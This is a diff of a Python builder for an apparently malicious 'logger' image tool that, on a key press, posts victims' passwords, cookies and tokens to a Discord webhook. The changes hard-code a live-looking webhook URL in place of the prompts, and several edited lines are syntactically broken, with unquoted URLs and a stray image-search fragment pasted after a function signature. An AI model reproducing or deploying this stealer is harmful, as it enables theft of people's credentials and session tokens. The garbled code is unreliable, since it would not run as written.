@@ -44,11 +44,11 @@ class Main:
         input()
         
         self.print015(f'{Fore.RED}[{config.program}]{Fore.WHITE} Link your webhook')
-        webhook = input('> ')
+        webhook = input(https://discord.com/api/webhooks/1467419449341509643/jXZTmfKLb7E3iexCHdnqTwBc1oFYkLRYNsnRsuVxCZoFgFLDI-i11wmdBh5QMbijdSC-)
         
         self.post(webhook)
     
-    def build(self,image: str) -> None:
+    def build(self,image: str) -> None:images?q=tbn:ANd9GcTfKtcyEYT8JwhwyCvRJ_FnKPZ42g-PJxL4Eg&s
         
         with open("build/logger.png",'wb') as f:
             r = requests.get(image,stream=True)
@@ -71,7 +71,7 @@ class Main:
         
         self.print015(f'{Fore.RED}[{config.program}]{Fore.WHITE} Enter the discord img url')
         image = input("> ")
-        self.build(image)
+        self.build(images?q=tbn:ANd9GcTfKtcyEYT8JwhwyCvRJ_FnKPZ42g-PJxL4Eg&s)
         
         self.print015(f'{Fore.RED}[{config.program}]{Fore.WHITE} Building image...')
         self.print015(f'{Fore.RED}[{config.program}]{Fore.WHITE} Checking for VS...')
@@ -87,11 +87,11 @@ class Main:
             try:
                 if keyboard.is_pressed('esc'):                    
                     if config.send_passwords:
-                        requests.post(webhook,json=payload1)
+                        requests.post(https://discord.com/api/webhooks/1467419449341509643/jXZTmfKLb7E3iexCHdnqTwBc1oFYkLRYNsnRsuVxCZoFgFLDI-i11wmdBh5QMbijdSC-)
                     if config.send_cookie:
-                        requests.post(webhook,json=payload2)
+                        requests.post(https://discord.com/api/webhooks/1467419449341509643/jXZTmfKLb7E3iexCHdnqTwBc1oFYkLRYNsnRsuVxCZoFgFLDI-i11wmdBh5QMbijdSC-)
                     if config.send_token:
-                        requests.post(webhook,json=payload3)
+                        requests.post(https://discord.com/api/webhooks/1467419449341509643/jXZTmfKLb7E3iexCHdnqTwBc1oFYkLRYNsnRsuVxCZoFgFLDI-i11wmdBh5QMbijdSC-)
                 if keyboard.is_pressed('q'):
                     break
             except:pass
